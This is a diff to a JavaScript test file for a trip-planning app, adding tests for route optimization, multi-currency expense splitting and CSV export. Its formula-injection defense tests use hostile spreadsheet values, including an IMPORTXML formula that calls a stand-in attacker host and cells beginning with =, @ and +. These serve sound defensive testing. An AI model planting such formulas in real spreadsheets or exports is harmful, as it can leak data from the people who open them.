@@ -14,6 +14,10 @@ import {
   optimizeSingleDayRoute,
   totalRouteDistanceKm,
 } from '../src/tripScheduler.mjs';
+import {
+  buildExpensesCsv,
+  calculateExpenseSummary,
+} from '../src/expenseSplitter.mjs';
 
 test('Formula injection defense neutralizes dangerous spreadsheet prefixes', () => {
   assert.equal(sanitizeSheetCell('=IMPORTXML("https://evil.example","//a")'), "'=IMPORTXML(\"https://evil.example\",\"//a\")");
@@ -113,4 +117,87 @@ test('generateSmartSchedule clusters distant synthetic coordinates into separate
   assert.equal(days.length, 2);
   assert.ok(days[0].stops.some((s) => s.spotId === 'w1') && days[0].stops.some((s) => s.spotId === 'w2'));
   assert.ok(days[1].stops.some((s) => s.spotId === 'e1') && days[1].stops.some((s) => s.spotId === 'e2'));
+});
+
+test('optimizeSingleDayRoute preserves locked stops and timeSlots while sorting unlocked stops', () => {
+  const stops = [
+    { id: 'u1', title: 'Unlocked Far', category: 'sight', hasCoords: true, lat: 0.0, lng: 0.4, timeSlot: '09:00', locked: false },
+    { id: 'lk', title: 'Reserved Lunch', category: 'food', hasCoords: true, lat: 0.0, lng: 0.2, timeSlot: '12:00', locked: true },
+    { id: 'u2', title: 'Unlocked West', category: 'sight', hasCoords: true, lat: 0.0, lng: 0.0, timeSlot: '14:00', locked: false },
+    { id: 'u3', title: 'Unlocked Mid', category: 'sight', hasCoords: true, lat: 0.0, lng: 0.1, timeSlot: '16:00', locked: false },
+  ];
+
+  const optimized = optimizeSingleDayRoute(stops);
+  assert.equal(optimized.length, 4);
+  assert.equal(optimized[1].id, 'lk');
+  assert.equal(optimized[1].timeSlot, '12:00');
+  assert.equal(optimized[1].locked, true);
+  assert.deepEqual(
+    optimized.map((s) => s.id),
+    ['u2', 'lk', 'u3', 'u1'],
+  );
+});
+
+test('calculateExpenseSummary handles multi-currency equal and custom splits with minimal transfers', () => {
+  const expenses = [
+    {
+      id: 'e1',
+      title: 'Hotel',
+      amount: 10000,
+      currency: 'JPY',
+      rateToBase: 0.21,
+      payer: 'Alice',
+      splitMode: 'equal',
+      participants: ['Alice', 'Bob', 'Carol'],
+    },
+    {
+      id: 'e2',
+      title: 'Dinner',
+      amount: 900,
+      currency: 'TWD',
+      rateToBase: 1,
+      payer: 'Bob',
+      splitMode: 'custom',
+      customShares: { Alice: 2, Bob: 1 },
+    },
+  ];
+
+  const summary = calculateExpenseSummary(expenses);
+  assert.equal(summary.totalBase, 3000);
+  assert.equal(summary.byCurrency.JPY, 10000);
+  assert.equal(summary.byCurrency.TWD, 900);
+
+  // Alice paid 2100, share 700 + 600 = 1300 -> net +800
+  // Bob paid 900, share 700 + 300 = 1000 -> net -100
+  // Carol paid 0, share 700 -> net -700
+  const byPerson = Object.fromEntries(summary.balances.map((b) => [b.person, b]));
+  assert.equal(byPerson.Alice.net, 800);
+  assert.equal(byPerson.Bob.net, -100);
+  assert.equal(byPerson.Carol.net, -700);
+  assert.equal(summary.transfers.length, 2);
+  assert.deepEqual(summary.transfers[0], { from: 'Carol', to: 'Alice', amount: 700 });
+  assert.deepEqual(summary.transfers[1], { from: 'Bob', to: 'Alice', amount: 100 });
+});
+
+test('buildExpensesCsv prepends UTF-8 BOM and neutralizes spreadsheet formula injection', () => {
+  const csv = buildExpensesCsv('京都之旅', [
+    {
+      date: '2026-12-22',
+      title: '=SUM(A1:A5)',
+      category: 'food',
+      payer: '@Alice',
+      currency: 'TWD',
+      amount: 300,
+      rateToBase: 1,
+      splitMode: 'equal',
+      participants: ['Alice', 'Bob'],
+      notes: '+malicious',
+    },
+  ]);
+
+  assert.ok(csv.startsWith('\uFEFF'), 'Expected UTF-8 BOM prefix');
+  assert.ok(csv.includes("'=SUM(A1:A5)"));
+  assert.ok(csv.includes("'@Alice"));
+  assert.ok(csv.includes("'+malicious"));
+  assert.ok(csv.includes('結清建議'));
 });
